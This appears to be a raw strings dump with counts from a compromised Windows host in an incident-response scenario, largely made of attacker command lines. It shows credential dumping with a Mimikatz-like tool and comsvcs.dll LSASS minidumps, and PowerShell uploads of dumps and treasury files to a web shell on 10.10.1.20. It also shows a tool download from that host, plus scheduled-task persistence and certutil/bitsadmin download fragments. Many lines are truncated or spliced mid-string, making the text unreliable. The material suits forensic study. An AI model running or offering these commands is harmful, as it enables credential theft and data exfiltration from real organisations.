+      1  [DllImport("dbghelp.dll", SetLastError=true)] public static extern bool MiniDumpWriteDump(IntPtr h, int pid, IntPtr f, int type, IntPtr a, IntP
+      1 d line reported as threat: C:\Temp\mk2.exe(C:\Temp\mk2.exe C:\Temp\mk2.exe privilege::debug sekurlsa::tickets /export exit)
+      1 dLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.Message) " } } else { "COPYFAIL $rel" }
+      1 ding(Start-Process): name="ArgumentList"; value="\\fs01\Treasury"
+      1 \Device\Mup\fs01\Treasury\Settlements\SETTLE-20261205-1707.sig
+      1 \Device\HarddiskVolume4\Windows\System32\certutil.exe
+      1 \device\harddiskvolume4\temp\mk.exe
+      1 \device\harddiskvolume4\program files\elastic\agentinetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      1 \device\harddiskvolume4\program files\elastic\agent\data\elastic-agent-9.3.8-6fa41f\componenttpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      1 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86
+      1 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64
+      1 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64
+      1 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T16:44:17Z"}
+      1 DeleteLiveMiniDumps
+      1 DecemberSettlements-2026\Settlements
+      1 \DecemberSettlements-2026\Exceptionss
+      1 DecemberSettlements-2026\Exceptions
+      1 \DecemberSettlements-2026apping
+      1 debug "sekurlsa::tickets /expor
+      1 ::debug" "sekurlsa::minidum
+      1 ::debug sekurlsa::logonpasswords exit
+      1 ::debug sekurlsa::logonpasswords exi
+      1 ::debug","sekurlsa::logonpass
+      1 ::debug sekurlsa::cloudap exit
+      1 :debug sekurlsa::
+      1 ::debug "sekurlsa:
+      1 =%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d %B|15361=%d %B|3073=%d %B|2049=%d %B|11265=%d %B|13313=%d %B|
+      1 C:\Windows\SysWOW64\comsvcs.dll
+      1 \??\C:\Windows\system32\schtasks.exe
+      1 "C:\Windows\System32\rundll32.exe" "C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full
+      1 "C:\Windows\system32\rundll32.exe" "C:\Windows\system32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full
+      1 "C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 968 
+      1 & C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p "$M\lsass.dmp" full
+      1 "C:\Windows\system32\notepad.exe" "\\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv" 
+      1 "C:\Windows\system32\notepad.exe" "\\fs01\Treasury\Settlements\SETTLE-20261205-0915.csv" 
+      1 "C:\Windows\system32\net.exe" use T: \\fs01\Treasury /persistent:yes
+      1 " C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full 
+      1 c:\windows\system32\comsvcs.dll
+      1 "C:\Windows\system32\cmd.exe" /c "copy /b /y "C:\Users\a.berg\AppData\Local\Microsoft\Edge\User Data\Default\Affiliation Database-journal" "CloadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261205-1915.sig" 
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261205-1015.sig" 
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261205-0915.sig" 
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Safeguarding_Reconciliation_Dec2026.xlsx" 
+      1 C:\Windows\cfmon.batSoftware\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exeschtasks.exe /create /tn Timer /tr %systemroot%/lsmsrc.exe /sc onstart /ru SYSTEMroot\CIMV2SELECT * FROM Win32_PerfFormattedData_PerfProc_P
+      1 CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 & C:\Temp\mkx.exe "privilege::debug" "sekurlsa::minidump C:\Temp\loot\ws02\mimi\lsass.dmp" "sekurlsa::logonpasswords" "exit" 2>&1 | Out-File -Encoding utf8 "$M\lg2.txt"
+      1 "C:\Temp\mkx.exe" privilege::debug "sekurlsa::minidump C:\Temp\loot\ws02\mimi\lsass.dmp" sekurlsa::logonpasswords exit
+      1 "C:\Temp\mk_tk0.exe" privilege::debug "sekurlsa::tickets /export" exit
+      1 "C:\Temp\mk_tk0.exe" "C:\Temp\mk_tk0.exe" privilege::debug "sekurlsa::tickets /export" exit
+      1 "C:\Temp\mk_lg0.exe" privilege::debug sekurlsa::logonpasswords exit
+      1 "C:\Temp\mk_lg0.exe" "C:\Temp\mk_lg0.exe" privilege::debug sekurlsa::logonpasswords exit
+      1 & C:\Temp\mk.exe "privilege::debug" "sekurlsa::tickets /export" "exit" 2>&1 | Out-File -Encoding utf8 "$M\tickets.txt"
+      1 "C:\Temp\mk.exe" privilege::debug "sekurlsa::tickets /export" exit
+      1 + & C:\Temp\mk.exe "privilege::debug" "sekurlsa::logonpasswords" "exit" ...
+      1 "C:\Temp\mk.exe" privilege::debug sekurlsa::logonpasswords exit
+      1 "C:\Temp\mk.exe" privilege::debug sekurlsa::logonpa
+      1 "C:\Temp\mk.exe" privilege::debug sekurlsa::cloudap exit
+      1 & C:\Temp\mk.exe "privilege::debug" "lsadump::cache" "exit" 2>&1 | Out-File -Encoding utf8 "$M\cache.txt"
+      1 "C:\Temp\mk.exe" privilege::debug lsadump::cache exit
+      1 "C:\Temp\mk.exe" privilege::debug exit
+      1 & C:\Temp\mk.exe "pri
+      1 "C:\Temp\mk.exe" "C:\Temp\mk.exe" privilege::debug "sekurlsa::tickets /export" exit
+      1 "C:\Temp\mk.exe" "C:\Temp\mk.exe" privilege::debug lsadump::cache exit
+      1 "C:\Temp\mk_cp0.exe" privilege::debug sekurlsa::cloudap exit
+      1 & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exit" 2>&1 | Out-File -Encoding utf8 "$M\tickets.txt"
+      1 & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::logonpasswords" "exit" 2>&1 | Out-File -Encoding utf8 "$M\logon.txt"; "LG=" + (Get-Item "$M\logon.txt").Length
+      1 & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::logonpasswords" "exit" 2>&1 | Out-File -Encoding utf8 "$M\logon.txt"
+      1 & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::cloudap" "exit" 2>&1 | Out-File -Encoding utf8 "$M\cloudap.txt"
+      1 + & C:\Temp\mk2.exe "privilege::debug" "sekurlsa:.1.26100.9818
+      1 /c start /b schtasks
+      1 /c schtasks /f /create /sc minute
+      1 /c schtasks /delete /f /tn rhaegal
+      1 c schtasks /de
+      1 /c schtasks /Create /TN "WinUpdateSvc" /TR
+      1 /c schtasks /create /tn "microsoftedgeupdate" /tr "%temp%\edgeupdate.exe" /sc minute /mo 30 /f
+      1 /c schtasks /create /tn "
+      1 /c schtasks /create /sc onlogon /tn Ctfmon /tr C:\Windows\ctfmon.exe
+      1 /c schtasks /create /sc onlogon /tn
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn "{%RANDOM%}{%COMPUTERNAME%}
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn
+      1 /c schtasks /create /f /sc onl
+      1 /c schtasks /create /f /sc MINUTE /mo 3 /RL HIGHEST /tn/create /sc MINUTE /mo 3 /tn/zima.php?mine=XMRtimeout 3 > NUL
+      1 /c "schtasks /create /f/sc minute /mo 1 /tnshark /trc:
+      1 C schtasks /creat
+      1 CreateInstanceEnumAsync: Win32_Processor
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=storage.mojom.StorageService --lang=en-US --service-sandbox-type=service --startup-read-main-dll --metrics-shmem-handle=2588,i,9917232147672550249,15414845333682203680,524288 --field-trial-handle=2096,i,3299911480396553286,865629530780526531,262144 --variations-seed-version --pseudonymization-salt-hand
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=network.mojom.NetworkService --lang=en-US --service-sandbox-type=none --startup-read-main-dll --metrics-shmem-handle=1956,i,15579045524717513479,9461918206017836684,524288 --field-trial-handle=2096,i,3299911480396553286,865629530780526531,262144 --variations-seed-version --pseudonymization-salt-handle=
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=entity_extraction_service.mojom.Extractor --lang=en-US --service-sandbox-type=entity_extraction --onnx-enabled-for-ee --skip-read-main-dll --metrics-shmem-handle=6180,i,12187957216875443863,15049093973574790488,524288 --field-trial-handle=2096,i,3299911480396553286,865629530780526531,262144 --variation
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=edge_search_indexer.mojom.SearchIndexerInterfaceBroker --lang=en-US --service-sandbox-type=search_indexer --message-loop-type-ui --ssd-no-pressure-read-main-dll --metrics-shmem-handle=6728,i,10794160786448389339,18103554114890675589,524288 --field-trial-handle=2096,i,3299911480396553286,865629530780526
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=edge_search_indexer.mojom.SearchIndexerInterfaceBroker --lang=en-US --service-sandbox-type=search_indexer --message-loop-type-ui --ssd-no-pressure-read-main-dll --metrics-shmem-handle=6604,i,17230442643791480839,8553508165999118065,524288 --field-trial-handle=2596,i,5208913584851686329,1356350030625825
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=edge_search_indexer.mojom.SearchIndexerInterfaceBroker --lang=en-US --service-sandbox-type=search_indexer --message-loop-type-ui --ssd-no-pressure-read-main-dll --metrics-shmem-handle=3604,i,15589706062169911349,18002751990199308223,524288 --field-trial-handle=2896,i,16652732603536363879,17564718777347
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=chrome.mojom.UtilWin --lang=en-US --service-sandbox-type=none --message-loop-type-ui --skip-read-main-dll --metrics-shmem-handle=7068,i,9860340507802682437,9357476999022187709,524288 --field-trial-handle=2096,i,3299911480396553286,865629530780526531,262144 --variations-seed-version --pseudonymization-s
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=6 --ssd-no-pressure-read-main-dll --launch-time-ticks=12436403227 --metrics-shmem-handle=3904,i,6438922085467567321,17221616211144581741,1048576 --field-trial-handle=2096,i,32999114
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=5 --skip-read-main-dll --launch-time-ticks=12436434634 --metrics-shmem-handle=3944,i,6773553826279968862,8428239008594689062,1048576 --field-trial-handle=2096,i,3299911480396553286,
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --renderer-sub-type=pdf-renderer --pdf-renderer --pdf-shared-library --video-capture-use-gpu-memory-buffer --lang=en-US --js-flags=--jitless --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=8 --skip-read-main-dll --launch-time-ticks=12438728439 --metrics-shmem-handle=5676,i,235463
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --extension-process --renderer-sub-type=extension --init-isolate-as-foreground --pdf-shared-library --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=7 --skip-read-main-dll --launch-time-ticks=12438571044 --metrics-shmem-handle=406
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --gpu-recent-crash-count=0 --gpu-preferences=<REDACTED-B64> --startup-read-main-dll --metrics-shmem-handle=1752,i,4137028665370997283,6867348859147158516,262144 --field-trial-handle=2096,i,3299911480396553286,865629530780526531,262144 --variations-seed-version --pseudonymization-salt-handle=2100,i,2774402822769595046
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --disable-gpu-sandbox --gpu-vendor-id=5140 --gpu-device-id=140 --gpu-sub-system-id=0 --gpu-revision=0 --gpu-driver-version=10.0.26100.9818 --gpu-preferences=<REDACTED-B64> --use-gl=angle --use-angle=d3d11-warp-webgl --ssd-no-pressure-read-main-dll --metrics-shmem-handle=7008,i,12701130864557781507,75283108715170518,2
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --disable-gpu-sandbox --gpu-vendor-id=5140 --gpu-device-id=140 --gpu-sub-system-id=0 --gpu-revision=0 --gpu-driver-version=10.0.26100.9818 --gpu-preferences=<REDACTED-B64> --use-gl=angle --use-angle=d3d11-warp-webgl --ssd-no-pressure-read-main-dll --metrics-shmem-handle=6616,i,13433441297094840313,4349911122763945019
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" "\\fs01\Treasury\Correspondent_Bank_Limits_2026.pdf" 
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.61\identity_helper.exe" --type=utility --utility-sub-type=winrt_app_id.mojom.WinrtAppIdService --lang=en-US --service-sandbox-type=windows_package_identity --skip-read-main-dll --metrics-shmem-handle=6676,i,17622067559985643075,994668403999117096,524288 --field-trial-handle=2844,i,4531268178451589735,9518818176641033042,262144 --variati
+      1 C:\Program Files (x86)\Mg]$c){ $r=$null; for($i=0;$i -lt 6;$i++){ try { $r=([wmiclass]'Win32_Process').Create($c); if($r.ReturnValue -eq 0){ return 0 } } catch {} ; Start-Sleep 2 }; return $r.ReturnValue }
+      1 /C powershell -Command "Invoke-WebRequest -Uri/C powershell -Command "Add-MpPreference -ExclusionPath
+      1 _cp0.exe privilege::debug sekurlsa::cloudap exit)
+      1 CORP.MIZANCHAIN.COMa.berg\\fs01\Treasury
+      1 _'); Copy-Item -Force -LiteralPath $f -Destination "$P\$n" -EA 0; if(Test-Path "$P\$n"){ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, "$P\$n") | Out-Null; "UP $((Get-Item "$P\$n").Length) $n" } else { "COPYFAIL $f" } } else { "NOSRC $f" } }
+      1 Copy-Item C:\Temp\mk.exe C:\Temp\mkx.exe -Force -EA 0
+      1 comsvcs.dll, minidump (get-process lsass
+      1 comsvcs.dll, MiniDump $p
+      1 comsvcs.dll, minidump
+      1 comsvcs.dll,
+      1         Command Path = C:\Temp\mk.exe\Temp\mk.exe
+      1 	CommandLine=try { (Get-Command cmd.exe).Source; $r=([wmiclass]'Win32_Process').Create('C:\Windows\System32\cmd.exe /c echo f > C:\f.txt'); "f=$($r.ReturnValue)" } catch { "f=$($_.Exception.Message)" }
+      1 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) 
+      1 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $f.FullName) | Out-Null; "UP $((Get-Item $f.FullName).Length) $n" } catch { "UPERR 
+      1 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $f.FullName) | Out-Null; "
+      1 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $f.FullNam
+      1 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-77777
+      1 	CommandLine=try { $si=New-CimInstance -ClassName Win32_ProcessStartup -ClientOnly; $si
+      1 	CommandLine="secure=" + (Test-ComputerSecureChannel) + " user=" + ((quser 2>$null | Select-Object -Skip 1 | % { ($_ -split "\s+")[1] }) -join ",") + " workday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.exe" | ? { $_.CommandLine -like "*workday.ps1*" }).Count
+      1 	CommandLine=if(Test-Path C:\Temp\mk.exe){ $i=Get-Item C:\Temp\mk.exe; "SZ=" + $i.Length + " ATTR=" + $i.Attributes; (Get-Acl C:\Temp\mk.exe).Access | % { "$($_.IdentityReference) $($_.FileSystemRights) $($_.AccessControlType)" } | Select -First 6 }
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.Message) " } } else { "COP
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.M
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "alue="PhotosSquare150x150Logo.scale-125.png"
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -L
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\ine
+      1 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:
+      1 	CommandLine=if(-not(Test-Path C:\Temp\mk.exe)){ try{ Invoke-WebRequest -UseBasicParsing 'http://10.10.1.20/uploads/kyc/CUS-777777/mk.exe' -OutFile C:\Temp\mk.exe }catch{ "dlfail $($_.Exception.Message)" } }
+      1 	CommandLine=if((Get-Item "$M\lsass.dmp" -EA 0).Length -gt 0){ $wc=New-Object Net.WebClient; $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i240_ws02__mimi__lsass.dmp',"$M\lsass.dmp") | Out-Null; "UPOK" } else { "NOFILE" }
+      1 	CommandLine=  if($ok){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Ge
+      1 	CommandLine=  if($ok){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C
+      1 	CommandLine=function WRun([string]$c){ $r=$null; for($i=0;$i -lt 6;$i++){ try { $r=([wmiclass]'Win32_Process').Create($c); if($r.ReturnValue -eq 0){ return 0 } } catch {} ; Start-Sleep 2 }; return $r.Retur
+      1 	CommandLine=& C:\Temp\mk.exe "privilege::debug" "lsadump::cache" "exit" 2>&1 | Out-File -Encoding utf8 "$M\cache.txt"
+      1 	CommandLine=& C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exit" 2>&1 | Out-File -Encoding utf8 "$M\tickets.txt"
+      1 	CommandLine=& C:\Temp\mk2.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"      Host Application = C:\Windows\system32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command & {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001}; &  'C:
+      1 	CommandLine=& C:\Temp\mk2.exe "privilege::debug" "sekurlsa::cloudap" "exit" 2>&1 | Out-File -Encoding utf8 "$M\cloudap.txt"
+      1 	CommandLine=& cmd.exe /c "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p C:\Temp\loot\ws02\mimi\lsass.dmp full" 2>&1 | Out-String
+      1 	CommandLine=& cmd.exe /c "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p $M\lsass.dmp full" 2>&1 | Out-String
+      1 	CommandLine=    $ProcessorInfo = Get-CimInstance Win32_Processor | Select-Object ProcessorId, DeviceId, Name, Description, NumberOfLogicalProcessors, Manufacturer
+      1 	CommandLine=    $p="C:\Temp\mk_$tag$i.exe"; Copy-Item C:\Temp\mk.exe $p -Force -EAkvolume4\programdata\microsoft\windows defender advanced threat protection\platform\versions\10.8845.26090.1016-0\mssense.exe
+      1 	CommandLine=$o=RunMK 'tick' @("privilege::debug","sekurlsa::tickets /export","exit"); $o | Out-File -Enco
+      1 	CommandLine=$o=RunMK 'logon' @("privilege::debug","sekurlsa::logonpasswords","exit"); $o | Out-File -Encoding utf8 "$M\logon.txt"
+      1 	CommandLine=$o=RunMK 'lg' @("privilege::debug","sekurlsa::logonpasswords","exit"); $o | Out-File -Encoding utf8 "$M\logon.txt"; "LG=" + $o.Length
+      1 	CommandLine=$o=RunMK 'cp' @("privilege::debug","sekurlsa::cloudap","exit"); $o | Out-File -Encoding utf8 "$M\cloudap.txt"; "CP=" + $o.Length
+      1 	CommandLine=$o=RunMK 'cloud' @("privilege::debug","sekurlsa::cloudap","exit"); $o | Out-File -Encoding utf8 "$M\cloudap.txt"
+      1 CommandInvocation(Invoke-WebRequest): "Invoke-WebRequest"
+      1 /cmd.php/C schtasks /create /tn \System\SecurityServiceU
+      1 cmd.exe /c schtasks /Delete /TN FleetComputeM4Boot /F >nul 2>&1
+      1 cmd.exe /c schtasks /Create /TN FleetComputeM4Agent /SC ONSTART /RU SYSTEM /RL HIGHEST /F /TR
+      1 cmd.exe /c powershellmsiexec.execertutil.exewget.exewmic
+      1 & cmd.exe /c "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p C:\Temp\loot\ws02\mimi\lsass.dmp full" 2>&1 | Out-String
+      1 & cmd.exe /c "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p $M\lsass.dmp full" 2>&1 | Out-String
+      1 cmd /c certutil -dec
+      1 Client).DownloadString(-nop -e
+      1 :CLEARTEXT
+      1 CLEARTEX
+      1 ckyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      1 <CertVerifyCertificateChainPolicy><Policy type="CERT_CHAIN_POLICY_SSL" constant="4"/><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"/><CertificateChain chainRef="{0153D76A-24CF-4F48-8A13-0AA775581F56}"/><Flags value="0"/><SSLAdditionalPolicyInfo authType="server" serverName="velociraptor-client.agenticir.si"><IgnoreFlags value="0"/
+      1 certutil-urlcache/urlcache -f  /f  ftp://kerberos 
+      1 certutil -urlcache -split -f httpcertutil.exe -urlcache -split -f http
+      1 certutil -urlcach
+      1 -certutil.resou
+      1 certutil.exe -urlcache -split -f "https://
+      1 \certutil.exe -encode\\?\globalroot\device\harddiskvolumeshadowcopy
+      1 certutil.exe -decode 
+      1 certutil.exe -decode
+      1 certutil.exe  -decode 
+      1 & certutil -decode
+      1 certutil -decode 
+      1 certutil -decode
+      1 certutil  -decode 
+      1 certutil -addstore -f root 
+      1 certutil -addstore -f root
+      1 /c certutil.exe -decode 
+      1 &{C5221271-A38C-48D9-AF10-9911696876B4}
+      1 {C498F2D9-A77C-3D4B-A1A5-12CC7B99115D}
+      1 C-48D9-AF10-9911696876B4}
+      1 bitsadmin /transfer "%s" %s %s
+      1 bitsadmin /transferregsvr32 /i:httprundll32 javascript:
+      1 bitsadmin /priority .wsf
+      1 bitsadmin.exe 
+      1 \bitsadmin.e
+      1 &bitsadmin
+      1 & bitsadmin
+      1 amd64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.9974_none_25d1fd4e657fa4f5\schtasks.exe
+      1 amd64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_0e54eae850074572\comsvcs.dll
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca.manifest
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca\certenc.dll
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10.manifest
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10\certenc.dll
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc.manifest
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc\bitsadmin.exe
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1150_none_e8f8e178bc55f481.manifest
+      1 amd64_microsoft-product-d..versioninfo-dynamic_31bf3856ad364e35_10.26141.26100.9974_none_17c2991111bec6d6.manifest
+      1 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd.manifest
+      1 AM9911~2.MAN
+      1 AM9911~1.MAN
+      1 adm.r.cruz
+      1 | Add-Member -NotePropertyName WorkingDirectory -NotePropertyValue 'C:\' -Force; $r=Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='C:\Windows\System32\cmd.exe /c echo d > C:\d.txt'; ProcessStartupInformation=$si}; "d=$($r.ReturnValue)" } catch { "d=$($_.Exception.Message)" }
